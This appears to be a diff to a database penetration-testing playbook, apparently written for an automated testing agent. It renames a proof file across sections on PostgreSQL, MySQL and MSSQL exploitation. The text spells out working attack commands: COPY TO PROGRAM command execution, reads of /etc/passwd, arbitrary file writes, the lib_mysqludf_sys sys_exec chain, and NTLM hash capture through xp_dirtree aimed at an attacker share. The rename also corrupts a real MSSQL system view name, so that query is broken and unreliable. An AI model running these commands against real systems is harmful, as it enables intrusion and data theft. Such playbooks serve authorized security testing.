@@ -421,7 +421,7 @@ SECTION A — POSTGRESQL
    primitive — flag as CONFIRMED once created and exercised once.
 
 3. COPY ... TO/FROM PROGRAM — direct RCE for a superuser-equivalent role:
-   copy (select 1) to program 'id > /tmp/.dm_proof 2>&1';
+   copy (select 1) to program 'id > /tmp/.lyra_proof 2>&1';
    copy t from program 'echo test';
    Requires pg_execute_server_program membership (superuser by default in
    many builds). Read the proof file back with a subsequent COPY FROM or a
@@ -430,7 +430,7 @@ SECTION A — POSTGRESQL
 4. File system read/write (superuser or pg_read/write_server_files roles):
    select pg_read_file('/etc/passwd', 0, 200);
    select lo_import('/etc/passwd');   -- large-object import = arbitrary file read
-   copy (select data) to '/tmp/.dm_proof';  -- arbitrary file write
+   copy (select data) to '/tmp/.lyra_proof';  -- arbitrary file write
    Any successful read of a sensitive path is a CONFIRMED finding.
 
 5. Sensitive data extraction: dump password hashes/PII sparingly, enough to
@@ -456,7 +456,7 @@ SECTION B — MYSQL / MARIADB
    primitive:
    show variables like 'secure_file_priv';  (empty = unrestricted, NULL = disabled)
    select load_file('/etc/passwd');
-   select 'proof' into outfile '/tmp/.dm_proof';
+   select 'proof' into outfile '/tmp/.lyra_proof';
    A user with FILE and secure_file_priv not set to NULL is a CONFIRMED
    file read/write finding.
 
@@ -464,7 +464,7 @@ SECTION B — MYSQL / MARIADB
    (or plugin dir writable): classic lib_mysqludf_sys chain writes a shared
    library via SELECT ... INTO DUMPFILE into @@plugin_dir, then
    CREATE FUNCTION sys_exec RETURNS INT SONAME 'lib_mysqludf_sys.so';
-   select sys_exec('id > /tmp/.dm_proof');
+   select sys_exec('id > /tmp/.lyra_proof');
    Only attempt this chain if FILE privilege AND a writable plugin_dir are
    BOTH already confirmed — otherwise report as a theoretical path only if
    preconditions are missing (do not fabricate success).
@@ -524,7 +524,7 @@ SECTION C — MSSQL (via impacket mssqlclient.py)
    Distributed Queries' enabled + sysadmin) can read arbitrary files or
    query other DBs: select * from openrowset(bulk 'C:\\path\\file.txt', single_clob) as f;
 
-8. Windows/AD integration: select auth_scheme from sys.dm_exec_connections
+8. Windows/AD integration: select auth_scheme from sys.lyra_exec_connections
    where session_id=@@spid; if Windows/Kerberos auth is used, xp_cmdshell or
    a captured NTLM hash (e.g. via xp_dirtree pointing at an attacker SMB
    share, if in scope for relay collection only) is a handoff to an AD/infra
